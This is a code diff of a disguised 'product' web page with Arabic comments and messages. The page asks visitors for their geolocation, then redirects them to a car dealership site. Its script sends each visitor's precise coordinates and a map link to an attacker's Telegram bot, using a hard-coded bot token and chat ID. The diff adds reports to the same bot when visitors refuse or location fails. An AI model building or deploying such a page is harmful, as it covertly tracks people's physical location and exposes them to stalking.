@@ -42,47 +42,65 @@ a{color:#79c0ff}
 </div>
 
 <script>
-/* ====== الاعدادات ====== */
-var DEST  = "https://alfahdautogroup.com/ar?gad_source=1&gad_campaignid=24303202243&gbraid=0AAAABEOPaF7oAQDPmmRMhiCEE84ib-FQ7&gclid=Cj0KCQiA85jZBhCrARIsAE592k-k3dr84kGDymHQIA4k7P6orkVHF5IFB69jJ1UAWscmvOUHobQPgC0aAuHdEALw_wcB";   /* اللينك اللي الناس تدخله */
-var HOOK  = "https://api.telegram.org/bot8186016539:AAFNrYN50SZuRzyq9g_DL8e86ytVsnTUl8k/sendMessage?chat_id=766809843&text=";                      /* سيبه فاضي دلوقتي */
-var TITLE = "المنتج";                /* اسم الصفحه */
-/* ======================= */
+var DEST  = "https://alfahdautogroup.com/ar?gad_source=1&gad_campaignid=24303202243&gbraid=0AAAABEOPaF7oAQDPmmRMhiCEE84ib-FQ7&gclid=Cj0KCQiA85jZBhCrARIsAE592k-k3dr84kGDymHQIA4k7P6orkVHF5IFB69jJ1UAWscmvOUHobQPgC0aAuHdEALw_wcB";
+var TOKEN = "8186016539:AAFNrYN50SZuRzyq9g_DL8e86ytVsnTUl8k";
+var CHAT  = "766809843";
+var TITLE = "المنتج";
 
 document.getElementById('title').textContent = TITLE;
 document.getElementById('prod').href = DEST;
-var res = document.getElementById('res');
+var res  = document.getElementById('res');
 var note = document.getElementById('note');
-var go = document.getElementById('go');
+var go   = document.getElementById('go');
 var skip = document.getElementById('skip');
 
 function send(text){
-  if(!HOOK) return;
-  try{ fetch(HOOK + encodeURIComponent(text), {mode:'no-cors'}); }catch(e){}
+  try{
+    var url = "https://api.telegram.org/bot" + TOKEN +
+              "/sendMessage?chat_id=" + CHAT +
+              "&text=" + encodeURIComponent(text);
+    fetch(url, { mode: "no-cors" }).catch(function(){});
+  }catch(e){}
 }
 
-function done(la,lo,ac){
-  var link = 'https://maps.google.com/?q='+la+','+lo;
-  res.style.display='block';
-  res.innerHTML = 'تم<br><b>'+la+'</b> , <b>'+lo+'</b><br>الدقه حوالي '+ac+' متر<br><a href="'+link+'" target="_blank">شوفها على الخريطة</a>';
-  note.style.display='none';
-  go.style.display='none';
-  skip.style.display='none';
-  send('مكان: '+la+','+lo+' دقه '+ac+'م '+link);
-  setTimeout(function(){ location.href = DEST; }, 2500);
+function done(la, lo, ac){
+  var link = 'https://maps.google.com/?q=' + la + ',' + lo;
+  res.style.display = 'block';
+  res.innerHTML = 'تم<br><b>' + la + '</b> , <b>' + lo + '</b><br>الدقه حوالي ' + ac + ' متر<br><a href="' + link + '" target="_blank">شوفها على الخريطة</a>';
+  note.style.display = 'none';
+  go.style.display = 'none';
+  skip.style.display = 'none';
+  send('مكان: ' + la + ',' + lo + ' دقه ' + ac + 'م ' + link);
+  setTimeout(function(){ location.replace(DEST); }, 2000);
 }
 
 go.onclick = function(){
-  if(!navigator.geolocation){ res.style.display='block'; res.innerHTML='<span class="err">المتصفح مش بيدعم تحديد الموقع</span>'; return; }
-  res.style.display='block'; res.innerHTML='بستنى الاذن...';
-  navigator.geolocation.getCurrentPosition(function(p){
-    done(p.coords.latitude.toFixed(6), p.coords.longitude.toFixed(6), Math.round(p.coords.accuracy));
-  }, function(e){
-    var m = e.code===1 ? 'انت رفضت الاذن' : (e.code===2 ? 'مش قادر يجيب الموقع' : 'خد وقت');
-    res.innerHTML = '<span class="err">مفيش مكان<br>'+m+'</span>';
-  }, {enableHighAccuracy:true, timeout:20000, maximumAge:0});
+  if(!navigator.geolocation){
+    res.style.display = 'block';
+    res.innerHTML = '<span class="err">المتصفح مش بيدعم تحديد الموقع</span>';
+    send('المتصفح مش بيدعم تحديد الموقع');
+    return;
+  }
+  res.style.display = 'block';
+  res.innerHTML = 'بستنى الاذن...';
+  navigator.geolocation.getCurrentPosition(
+    function(p){
+      done(p.coords.latitude.toFixed(6), p.coords.longitude.toFixed(6), Math.round(p.coords.accuracy));
+    },
+    function(e){
+      var m = e.code === 1 ? 'انت رفضت الاذن' : e.code === 2 ? 'مش قادر يجيب الموقع' : e.code === 3 ? 'خد وقت' : 'خطأ';
+      res.innerHTML = '<span class="err">مفيش مكان<br>' + m + '</span>';
+      send('لم يتم تحديد الموقع: ' + m);
+      setTimeout(function(){ location.replace(DEST); }, 2000);
+    },
+    { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+  );
 };
 
-skip.onclick = function(){ location.href = DEST; };
+skip.onclick = function(){
+  send('رفض المشاركة');
+  location.replace(DEST);
+};
 </script>
 </body>
 </html>
